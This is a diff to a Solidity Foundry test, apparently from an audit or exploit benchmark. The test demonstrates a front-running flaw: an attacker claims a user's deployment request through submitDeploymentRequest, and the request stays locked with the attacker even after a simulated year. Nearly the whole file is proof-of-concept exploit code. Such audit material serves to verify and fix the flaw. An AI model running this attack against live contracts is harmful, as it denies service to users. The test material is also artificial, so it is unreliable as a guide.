@@ -2,65 +2,49 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_108_L11_r1 is ExhibitHarness {
-    MockERC721 private nft;
-    address private attackerAddr = address(0xB0B);
-    address private legitWorker = address(0xCAFE);
-    address private victimAddr = address(0x1234);
-    bytes32 private projA;
-    bytes32 private projB;
-    bytes32 private requestA;
-    bytes32 private requestB;
-    uint256 private nftTokenId = 1;
-
-    function _setupNFT() private {
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-    }
-
-    function _createVictimRequest() private {
-        projA = keccak256("projectA");
-        vm.prank(victimAddr);
-        requestA = blueprint.createProjectIDAndDeploymentRequest(projA, "base64ProposalA", "serverA");
-    }
-
-    function _attackerCreatesAndClaims() private {
-        nft.mint(attackerAddr, nftTokenId);
-        projB = keccak256("projectB");
-        vm.prank(attackerAddr);
-        requestB = blueprint.createAgentWithNFT(projB, "base64ProposalB", address(0), "serverB", nftTokenId);
-        vm.prank(attackerAddr);
-        bool claimed = blueprint.submitDeploymentRequest(projB, requestB);
-        assertTrue(claimed, "attacker claim failed");
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1);
+        _impact("cond_front_run", 1);
 
-        _setupNFT();
-        _createVictimRequest();
+        address attacker = address(0xBEEF);
+        address legitWorker = address(0xCAFE);
+        address user = address(0x1234);
+        _attacker(attacker);
 
+        (bytes32 p1, bytes32 req1) = _createRequest(user, bytes32(uint256(1)), "proposal1", "server1");
+        (bytes32 p2, bytes32 req2) = _createRequest(user, bytes32(uint256(2)), "proposal2", "server2");
+
+        bytes4 sel = bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)"));
+
+        bytes memory data1 = abi.encodeWithSelector(sel, p1, req1);
         vm.prank(legitWorker);
-        bool okBefore = _probe(
-            "claimDeployment",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projA, requestA)
-        );
-        assertTrue(okBefore, "legit claim before failed");
+        bool okBefore = _probe("claimDeployment", address(blueprint), data1);
+        assertTrue(okBefore, "legit claim before attack failed");
 
-        _attackerCreatesAndClaims();
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(p2, req2);
 
+        // Long delay: no timeout should free the request.
+        vm.roll(block.number + 100000);
+        vm.warp(block.timestamp + 365 days);
+
+        bytes memory data2 = abi.encodeWithSelector(sel, p2, req2);
         vm.prank(legitWorker);
-        bool okAfter = _probe(
-            "claimDeployment",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projB, requestB)
-        );
-        assertFalse(okAfter, "legit claim after should fail");
+        bool okAfter = _probe("claimDeployment", address(blueprint), data2);
+        assertFalse(okAfter, "legit claim after attack succeeded");
 
-        assertEq(blueprint.getDeploymentProof(requestB), "", "proof should remain empty");
+        (, address worker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(worker, attacker, "request no longer stuck with attacker");
+    }
+
+    function _createRequest(address user, bytes32 pid, string memory prop, string memory url)
+        private
+        returns (bytes32, bytes32)
+    {
+        vm.prank(user);
+        bytes32 req = blueprint.createProjectIDAndDeploymentRequest(pid, prop, url);
+        return (pid, req);
     }
 }
